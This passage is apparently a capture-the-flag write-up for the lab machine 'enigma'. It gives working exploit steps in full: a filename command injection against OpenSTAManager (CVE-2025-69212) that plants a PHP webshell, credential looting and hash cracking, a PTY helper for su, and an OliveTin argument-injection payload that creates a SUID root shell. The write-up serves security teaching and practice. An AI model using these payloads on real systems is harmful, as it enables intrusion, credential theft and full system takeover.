+<p>The reuse works, and IT has emailed sarah the <strong>admin</strong> credentials for an OpenSTAManager instance at <code>support_001.enigma.htb</code>: <strong><code>admin : Ne3s4rtars78s</code></strong>. “Use the admin account for now” is a very common shortcut, and here it gives us the whole application.</p>
+<h2 id="Foothold-CVE-2025-69212-OpenSTAManager-P7M-Command-Injection"><a href="#Foothold-CVE-2025-69212-OpenSTAManager-P7M-Command-Injection" class="headerlink" title="Foothold - CVE-2025-69212 (OpenSTAManager P7M Command Injection)"></a>Foothold - CVE-2025-69212 (OpenSTAManager P7M Command Injection)</h2><h3 id="Fingerprinting-OpenSTAManager"><a href="#Fingerprinting-OpenSTAManager" class="headerlink" title="Fingerprinting OpenSTAManager"></a>Fingerprinting OpenSTAManager</h3><p>First let’s confirm what’s actually running on that vhost:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -i http://support_001.enigma.htb/ | grep -iE <span class="string">&quot;title|description&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">&lt;title&gt;Login&lt;/title&gt;</span><br><span class="line">&lt;meta name=&quot;description&quot; content=&quot;OpenSTAManager, the open source management software for technical assistance and electronic invoicing.&quot;&gt;</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>OpenSTAManager</strong> is an open-source Italian management suite for technical support and electronic invoicing. We log in by posting the admin credentials to the login endpoint and keep the session in a cookie jar:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">curl -s -c cj.txt -b cj.txt -i -X POST \</span><br><span class="line">  --data-urlencode <span class="string">&quot;username=admin&quot;</span> --data-urlencode <span class="string">&quot;password=Ne3s4rtars78s&quot;</span> \</span><br><span class="line">  <span class="string">&quot;http://support_001.enigma.htb/index.php?op=login&quot;</span> | grep -i location</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Location: /controller.php?id_module=1</span><br></pre></td></tr></table></figure></div>
+
+<p>A redirect to the dashboard means we’re logged in. As with any known application, the next step is the exact version, which OpenSTAManager prints in its UI:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -b cj.txt <span class="string">&quot;http://support_001.enigma.htb/controller.php?id_module=1&quot;</span> | grep -oiE <span class="string">&quot;2\.9\.[0-9]+&quot;</span> | <span class="built_in">sort</span> -u</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">2.9.8</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>OpenSTAManager 2.9.8.</strong> Looking for known issues on that version gives us <strong>CVE-2025-69212</strong>, an OS command injection in how the application decodes <strong>P7M</strong> files. P7M is the signed-XML container used for Italian electronic invoices. When you import a ZIP of invoices, OpenSTAManager extracts it and passes each <code>.p7m</code> <strong>filename</strong> to a shell command to decode it, without sanitising it. If the filename itself contains a shell payload, the server runs it during the import.</p>
+<h3 id="Finding-the-import-endpoint"><a href="#Finding-the-import-endpoint" class="headerlink" title="Finding the import endpoint"></a>Finding the import endpoint</h3><p>The bug sits in the electronic invoice import feature, so we need to know where that is. Looking at the links on the Sales Invoices module (<code>id_module=14</code>), we find the importer plugin:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -b cj.txt <span class="string">&quot;http://support_001.enigma.htb/controller.php?id_module=14&quot;</span> | grep -oiE <span class="string">&quot;id_plugin=[0-9]+|Importazione&quot;</span> | <span class="built_in">sort</span> -u</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">Importazione</span><br><span class="line">id_plugin=48</span><br></pre></td></tr></table></figure></div>
+
+<p>So the upload target is <code>id_module=14</code> and <code>id_plugin=48</code>, which is Sales invoices -&gt; <strong>Importazione FE</strong> (electronic invoice import).</p>
+<h3 id="Building-the-malicious-ZIP"><a href="#Building-the-malicious-ZIP" class="headerlink" title="Building the malicious ZIP"></a>Building the malicious ZIP</h3><p>Now the payload. The filename has to close the quoted argument in the decode command, run our command, and then reopen something that still ends in <code>.p7m</code> so the importer accepts it. Our command <code>cd</code>s into the web-accessible <code>files/</code> directory and writes a tiny PHP webshell there:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> zipfile</span><br><span class="line">cmd   = <span class="string">&#x27;cd files &amp;&amp; echo \&#x27;&lt;?php system($_GET[&quot;c&quot;]); ?&gt;\&#x27; &gt; SHELL.php&#x27;</span></span><br><span class="line">fname = <span class="string">f&#x27;invoice.p7m&quot;;<span class="subst">&#123;cmd&#125;</span>;echo &quot;.p7m&#x27;</span></span><br><span class="line"><span class="keyword">with</span> zipfile.ZipFile(<span class="string">&#x27;exploit.zip&#x27;</span>, <span class="string">&#x27;w&#x27;</span>) <span class="keyword">as</span> z:</span><br><span class="line">    z.writestr(fname, <span class="string">b&quot;DUMMY_P7M_CONTENT&quot;</span>)</span><br></pre></td></tr></table></figure></div>
+
+<p>The file content doesn’t matter at all, so <code>DUMMY_P7M_CONTENT</code> is fine. Only the name gets executed. We upload the ZIP to the importer plugin through <code>actions.php</code>:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">curl -s -b cj.txt \</span><br><span class="line">  -F <span class="string">&quot;blob1=@exploit.zip&quot;</span> -F <span class="string">&quot;op=save&quot;</span> -F <span class="string">&quot;id_module=14&quot;</span> -F <span class="string">&quot;id_plugin=48&quot;</span> \</span><br><span class="line">  <span class="string">&quot;http://support_001.enigma.htb/actions.php&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;id&quot;:1&#125;</span><br><span class="line">... An error has occurred ...</span><br><span class="line">Messaggio errore: Start tag expected, &#x27;&lt;&#x27; not found</span><br><span class="line">File: /var/www/html/openstamanager/src/Util/XML.php  Linea: 51</span><br></pre></td></tr></table></figure></div>
+
+<p>That looks like a failure, but it isn’t. The XML parser fails on our dummy content <em>after</em> the filename has already gone through the shell, so the webshell should already be written. Let’s check:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;http://support_001.enigma.htb/files/SHELL.php?c=id&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure></div>
+
+<p>We have code execution as <strong>www-data</strong>.</p>
+<h2 id="Looting-the-App-DB-Creds-to-haris"><a href="#Looting-the-App-DB-Creds-to-haris" class="headerlink" title="Looting the App - DB Creds to haris"></a>Looting the App - DB Creds to haris</h2><p>OpenSTAManager is a database application, and PHP apps keep their database credentials in a config file. Let’s save the webshell URL in a variable and grep for them:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">C=<span class="string">&#x27;http://support_001.enigma.htb/files/SHELL.php&#x27;</span></span><br><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=grep -iE &#x27;db_&#x27; /var/www/html/openstamanager/config.inc.php&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Php"><figure class="iseeu highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$db_host</span> = <span class="string">&#x27;localhost&#x27;</span>;</span><br><span class="line"><span class="variable">$db_username</span> = <span class="string">&#x27;brollin&#x27;</span>;</span><br><span class="line"><span class="variable">$db_password</span> = <span class="string">&#x27;Fri3nds@9099&#x27;</span>;</span><br><span class="line"><span class="variable">$db_name</span> = <span class="string">&#x27;openstamanager&#x27;</span>;</span><br></pre></td></tr></table></figure></div>
+
+<p><strong><code>brollin : Fri3nds@9099</code></strong>. OpenSTAManager stores its users in the <code>zz_users</code> table, so we dump it. While we’re there, we also check which local accounts have a real login shell, so we know which app users are worth cracking:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=mysql -u brollin -p&#x27;Fri3nds@9099&#x27; -N -e &#x27;use openstamanager; select id,username,password from zz_users;&#x27;&quot;</span> -G</span><br><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=grep -E &#x27;sh\$&#x27; /etc/passwd&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">1  admin  $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu</span><br><span class="line">2  haris  $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC</span><br><span class="line"></span><br><span class="line">root:x:0:0:root:/root:/bin/bash</span><br><span class="line">haris:x:1000:1000:,,,:/home/haris:/bin/bash</span><br></pre></td></tr></table></figure></div>
+
+<p><code>haris</code> is both an OpenSTAManager user <em>and</em> the only human account on the box. People who use the same password in two places rarely stop at two, so if we crack his app hash we probably have his system password too. It’s bcrypt (<code>$2y$</code>), which is hashcat mode <code>3200</code>:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC&#x27;</span> &gt; haris.hash</span><br><span class="line">hashcat -m 3200 -a 0 haris.hash rockyou.txt</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC:bestfriends</span><br></pre></td></tr></table></figure></div>
+
+<p><strong><code>haris : bestfriends</code></strong>.</p>
+<h2 id="User-Flag"><a href="#User-Flag" class="headerlink" title="User Flag"></a>User Flag</h2><h3 id="SSH-says-no"><a href="#SSH-says-no" class="headerlink" title="SSH says no"></a>SSH says no</h3><p>The obvious move is to SSH in with it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sshpass -p <span class="string">&#x27;bestfriends&#x27;</span> ssh -o StrictHostKeyChecking=no haris@10.129.38.145 <span class="built_in">id</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">haris@10.129.38.145: Permission denied (publickey).</span><br></pre></td></tr></table></figure></div>
+
+<p>SSH only accepts keys, so the password doesn’t help there. We still have a shell on the box as www-data, though, so we can just <code>su</code> to haris from inside it.</p>
+<h3 id="su-through-a-PTY-helper"><a href="#su-through-a-PTY-helper" class="headerlink" title="su through a PTY helper"></a>su through a PTY helper</h3><p>The catch is that <code>su</code> reads the password from a real terminal, not from stdin, so piping <code>echo bestfriends | su haris</code> doesn’t work, and a webshell has no terminal. The fix is to give <code>su</code> a pseudo-terminal. We drop a small Python helper on the box that forks a PTY, runs <code>su haris -c &lt;cmd&gt;</code> inside it, types the password once the prompt is up, and prints everything that comes back:</p>
+<div class="highlight-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># /tmp/.se.py  - run a command as haris via a PTY</span></span><br><span class="line"><span class="keyword">import</span> os, pty, time, sys</span><br><span class="line">cmd = sys.argv[<span class="number">1</span>]</span><br><span class="line">pid, fd = pty.fork()</span><br><span class="line"><span class="keyword">if</span> pid == <span class="number">0</span>:</span><br><span class="line">    os.execvp(<span class="string">&#x27;su&#x27;</span>, [<span class="string">&#x27;su&#x27;</span>, <span class="string">&#x27;haris&#x27;</span>, <span class="string">&#x27;-c&#x27;</span>, cmd])</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    time.sleep(<span class="number">0.4</span>); os.write(fd, <span class="string">b&#x27;bestfriends\n&#x27;</span>)</span><br><span class="line">    out = <span class="string">b&#x27;&#x27;</span></span><br><span class="line">    <span class="keyword">while</span> <span class="literal">True</span>:</span><br><span class="line">        <span class="keyword">try</span>: d = os.read(fd, <span class="number">4096</span>)</span><br><span class="line">        <span class="keyword">except</span> OSError: <span class="keyword">break</span></span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">not</span> d: <span class="keyword">break</span></span><br><span class="line">        out += d</span><br><span class="line">    sys.stdout.buffer.write(out)</span><br></pre></td></tr></table></figure></div>
+
+<p>Now any command can run as haris with a single webshell request:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=python3 /tmp/.se.py &#x27;id; cat /home/haris/user.txt&#x27;&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Password:</span><br><span class="line">uid=1000(haris) gid=1000(haris) groups=1000(haris),100(users)</span><br><span class="line">3c3f7d75a684b968c22794950aac82c1</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>USER FLAG: <code>3c3f7d75a684b968c22794950aac82c1</code></strong></p>
+<h2 id="Privilege-Escalation-OliveTin-Guest-Exec-Argument-Injection"><a href="#Privilege-Escalation-OliveTin-Guest-Exec-Argument-Injection" class="headerlink" title="Privilege Escalation - OliveTin Guest Exec + Argument Injection"></a>Privilege Escalation - OliveTin Guest Exec + Argument Injection</h2><h3 id="A-root-service-on-loopback"><a href="#A-root-service-on-loopback" class="headerlink" title="A root service on loopback"></a>A root service on loopback</h3><p>Looking around the box as haris, we find a service the external scan never showed, because it only listens on loopback:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=ss -tlnp 2&gt;/dev/null | grep 1337; ps -eo user,cmd | grep -i &#x27;[O]liveTin&#x27;&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">LISTEN 0  4096  127.0.0.1:1337  0.0.0.0:*</span><br><span class="line">root      /usr/local/bin/OliveTin</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>OliveTin</strong>, running as <strong>root</strong> on <code>127.0.0.1:1337</code>. OliveTin is a small web front-end that turns predefined shell commands into buttons (“actions”) so people can run them from a browser. Everything about how it behaves is in its config, so let’s read it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=cat /etc/OliveTin/config.yaml&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<p>Here are the parts that matter:</p>
+<div class="highlight-container" data-rel="Yaml"><figure class="iseeu highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">  <span class="bullet">-</span> <span class="attr">title:</span> <span class="string">Backup</span> <span class="string">Database</span></span><br><span class="line">    <span class="attr">id:</span> <span class="string">backup_database</span></span><br><span class="line">    <span class="attr">shell:</span> <span class="string">&quot;mysqldump -u <span class="template-variable">&#123;&#123; db_user &#125;&#125;</span> -p&#x27;<span class="template-variable">&#123;&#123; db_pass &#125;&#125;</span>&#x27; <span class="template-variable">&#123;&#123; db_name &#125;&#125;</span> &gt; /opt/backups/backup.sql&quot;</span></span><br><span class="line">    <span class="attr">arguments:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">db_user</span></span><br><span class="line">        <span class="attr">type:</span> <span class="string">ascii_identifier</span></span><br><span class="line">        <span class="attr">default:</span> <span class="string">backup_svc</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">db_pass</span></span><br><span class="line">        <span class="attr">type:</span> <span class="string">password</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">db_name</span></span><br><span class="line">        <span class="attr">type:</span> <span class="string">ascii_identifier</span></span><br><span class="line">        <span class="attr">default:</span> <span class="string">production</span></span><br><span class="line"></span><br><span class="line"><span class="attr">authRequireGuestsToLogin:</span> <span class="literal">false</span>      <span class="comment"># guests don&#x27;t need to log in</span></span><br><span class="line"><span class="attr">defaultPermissions:</span></span><br><span class="line">  <span class="attr">view:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">exec:</span> <span class="literal">true</span>                          <span class="comment"># ...and guests can execute actions</span></span><br></pre></td></tr></table></figure></div>
+
+<p>Two problems in the same file:</p>
+<ol>
+<li><code>authRequireGuestsToLogin: false</code> together with <code>exec: true</code> in <code>defaultPermissions</code> means <strong>anyone who can reach the API can run actions, with no authentication at all</strong>.</li>
+<li>The <code>backup_database</code> action puts the user-supplied <code>db_pass</code> straight into a shell string, inside single quotes: <code>-p&#39;&#123;&#123; db_pass &#125;&#125;&#39;</code>. <code>db_user</code> and <code>db_name</code> are typed as <code>ascii_identifier</code>, so OliveTin validates them. <code>db_pass</code> is typed as <code>password</code>, which allows almost any character, including a single quote. That’s a textbook <strong>argument injection</strong>: we close the quote, add our own commands, and they run as whatever user OliveTin runs as, which is <strong>root</strong>.</li>
+</ol>
+<h3 id="The-loopback-firewall"><a href="#The-loopback-firewall" class="headerlink" title="The loopback firewall"></a>The loopback firewall</h3><p>There’s one wrinkle. The first time we tried to talk to port 1337 from the www-data webshell, the connection just hung. There’s a <strong>UID-based firewall rule</strong> that drops www-data’s loopback traffic to that port. haris, however, is allowed:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># from www-data: blocked</span></span><br><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=curl -s --max-time 8 -o /dev/null -w &#x27;HTTP %&#123;http_code&#125;&#x27; http://127.0.0.1:1337/&quot;</span> -G</span><br><span class="line"><span class="comment">#   -&gt; HTTP 000   (timed out)</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># as haris: allowed</span></span><br><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=python3 /tmp/.se.py &#x27;curl -s --max-time 8 -o /dev/null -w \&quot;HTTP %&#123;http_code&#125;\&quot; http://127.0.0.1:1337/&#x27;&quot;</span> -G</span><br><span class="line"><span class="comment">#   -&gt; HTTP 200</span></span><br></pre></td></tr></table></figure></div>
+
+<p>So the API call has to come <em>from haris</em>, and our PTY helper already does exactly that.</p>
+<h3 id="Crafting-the-payload"><a href="#Crafting-the-payload" class="headerlink" title="Crafting the payload"></a>Crafting the payload</h3><p>We build the JSON for the <code>backup_database</code> action. <code>db_user</code> and <code>db_name</code> keep their defaults. <code>db_pass</code> starts with <code>x&#39;</code> to close the quote, then chains our commands: copy bash to <code>/tmp/rootbash</code> and make it SUID, then copy the root flag somewhere world-readable. The trailing <code>#</code> comments out the leftover <code>&#39; production &gt; /opt/backups/backup.sql</code> so the rest of the line doesn’t break anything:</p>
+<div class="highlight-container" data-rel="Json"><figure class="iseeu highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;actionId&quot;</span><span class="punctuation">:</span> <span class="string">&quot;backup_database&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;arguments&quot;</span><span class="punctuation">:</span> <span class="punctuation">[</span></span><br><span class="line">    <span class="punctuation">&#123;</span><span class="attr">&quot;name&quot;</span><span class="punctuation">:</span> <span class="string">&quot;db_user&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;value&quot;</span><span class="punctuation">:</span> <span class="string">&quot;backup_svc&quot;</span><span class="punctuation">&#125;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="punctuation">&#123;</span><span class="attr">&quot;name&quot;</span><span class="punctuation">:</span> <span class="string">&quot;db_pass&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;value&quot;</span><span class="punctuation">:</span> <span class="string">&quot;x&#x27; ; cp /bin/bash /tmp/rootbash ; chmod 4755 /tmp/rootbash ; cat /root/root.txt &gt; /tmp/rr ; chmod 644 /tmp/rr ; #&quot;</span><span class="punctuation">&#125;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="punctuation">&#123;</span><span class="attr">&quot;name&quot;</span><span class="punctuation">:</span> <span class="string">&quot;db_name&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;value&quot;</span><span class="punctuation">:</span> <span class="string">&quot;production&quot;</span><span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">]</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>After templating, the shell line OliveTin runs as root looks like this:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysqldump -u backup_svc -p<span class="string">&#x27;x&#x27;</span> ; <span class="built_in">cp</span> /bin/bash /tmp/rootbash ; <span class="built_in">chmod</span> 4755 /tmp/rootbash ; <span class="built_in">cat</span> /root/root.txt &gt; /tmp/rr ; <span class="built_in">chmod</span> 644 /tmp/rr ; <span class="comment">#&#x27; production &gt; /opt/backups/backup.sql</span></span><br></pre></td></tr></table></figure></div>
+
+<p>We save the payload as <code>/tmp/p2.json</code> and send it to OliveTin’s <code>StartActionAndWait</code> API endpoint, running the <code>curl</code> as haris through the PTY helper:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># payload written to /tmp/p2.json; call StartActionAndWait as haris</span></span><br><span class="line">curl -s -X POST -H <span class="string">&#x27;Content-Type: application/json&#x27;</span> -H <span class="string">&#x27;Connect-Protocol-Version: 1&#x27;</span> \</span><br><span class="line">  --data @/tmp/p2.json \</span><br><span class="line">  http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartActionAndWait</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Json"><figure class="iseeu highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;logEntry&quot;</span><span class="punctuation">:</span><span class="punctuation">&#123;</span><span class="attr">&quot;actionTitle&quot;</span><span class="punctuation">:</span><span class="string">&quot;Backup Database&quot;</span><span class="punctuation">,</span><span class="attr">&quot;output&quot;</span><span class="punctuation">:</span><span class="string">&quot;mysqldump: [Warning] Using a password on the command line interface can be insecure.\nUsage: mysqldump [OPTIONS] database [tables] ...&quot;</span><span class="punctuation">&#125;</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure></div>
+
+<p><code>mysqldump</code> prints its usage text because of our broken arguments, and that doesn’t matter. Everything after the first <code>;</code> has already run as root.</p>
+<h2 id="Root-Flag"><a href="#Root-Flag" class="headerlink" title="Root Flag"></a>Root Flag</h2><p>Let’s check what root left for us:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=ls -la /tmp/rootbash /tmp/rr; cat /tmp/rr&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">-rwsr-xr-x 1 root root 1446024 Jul  3 08:36 /tmp/rootbash</span><br><span class="line">-rw-r--r-- 1 root root      33 Jul  3 08:36 /tmp/rr</span><br><span class="line">49724e793dff6bc2f10ca3dd7b8b22a7</span><br></pre></td></tr></table></figure></div>
+
+<p>A root-owned SUID bash and the root flag. To show we really have root, we run the SUID bash with <code>-p</code> (so bash keeps the elevated effective UID instead of dropping it) straight from the www-data webshell:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$C</span>&quot;</span> --data-urlencode <span class="string">&quot;c=/tmp/rootbash -p -c &#x27;id; hostname; cat /root/root.txt&#x27;&quot;</span> -G</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">uid=33(www-data) gid=33(www-data) euid=0(root) groups=33(www-data)</span><br><span class="line">enigma</span><br><span class="line">49724e793dff6bc2f10ca3dd7b8b22a7</span><br></pre></td></tr></table></figure></div>
+
+<p><code>euid=0(root)</code>. The box is ours.</p>
+<p><strong>ROOT FLAG: <code>49724e793dff6bc2f10ca3dd7b8b22a7</code></strong></p>
